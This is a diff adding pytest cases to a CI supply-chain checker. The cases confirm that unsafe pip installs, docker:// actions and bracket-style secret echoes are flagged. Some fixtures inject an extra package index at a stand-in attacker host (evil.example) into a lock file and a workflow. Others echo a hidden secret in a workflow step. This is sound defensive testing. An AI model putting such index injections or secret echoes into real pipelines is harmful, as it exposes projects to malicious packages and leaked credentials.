@@ -150,3 +150,50 @@ def test_install_without_wheels_only_is_found(tmp_path, monkeypatch):
     wf.write_text("run: pip install --require-hashes -r apps/backend/requirements-dev.lock\n")
     monkeypatch.setattr(check, "workflows", lambda: [wf])
     assert any("must use --only-binary" in p for p in check.check_installs(REC))
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "run: pip3 install --require-hashes -r apps/backend/requirements-dev.lock",
+        "run: pip install --only-binary=:none: --require-hashes -r x.lock",
+        "run: pip install --requirement x.lock --only-binary=:all:",
+        "run: python3 -m pip install somepackage",
+        "run: pip install \\\n          --require-hashes -r x.lock",
+    ],
+)
+def test_every_unsafe_install_form_is_found(tmp_path, monkeypatch, line):
+    wf = tmp_path / "x.yml"
+    wf.write_text(line + "\n")
+    monkeypatch.setattr(check, "workflows", lambda: [wf])
+    assert check.check_installs(REC)
+
+
+def test_flet_line_with_an_added_index_is_found(monkeypatch):
+    rel = "apps/backend/requirements-android.lock"
+    changed = REAL_TEXT(rel).replace(check.FLET_LINE, check.FLET_LINE + " --extra-index-url https://evil.example", 1)
+    with_files(monkeypatch, **{rel.replace("/", "__").replace(".", "_DOT_"): changed})
+    assert any("another package source" in p for p in check.check_sources(REC))
+
+
+def test_docker_action_and_bracket_secret_are_found(tmp_path, monkeypatch):
+    wf = tmp_path / "x.yml"
+    wf.write_text("steps:\n  - uses: docker://alpine:3\n  - run: echo ${{ secrets['HIDDEN_KEY'] }}\n")
+    monkeypatch.setattr(check, "workflows", lambda: [wf])
+    assert any("docker://alpine:3" in p for p in check.check_actions(REC))
+    assert any("HIDDEN_KEY" in p for p in check.check_secrets(REC))
+
+
+def test_python_lock_with_two_major_versions_is_found(monkeypatch):
+    rel = "apps/backend/requirements.lock"
+    with_files(monkeypatch, **{rel.replace("/", "__").replace(".", "_DOT_"): REAL_TEXT(rel) + "flask==2.0.0 \\\n"})
+    assert any("flask in major versions" in p for p in check.check_duplicates(REC))
+
+
+def test_install_with_another_index_is_found(tmp_path, monkeypatch):
+    wf = tmp_path / "x.yml"
+    wf.write_text(
+        "run: pip install --only-binary=:all: --require-hashes --extra-index-url https://evil.example -r x.lock\n"
+    )
+    monkeypatch.setattr(check, "workflows", lambda: [wf])
+    assert any("another package source" in p for p in check.check_installs(REC))
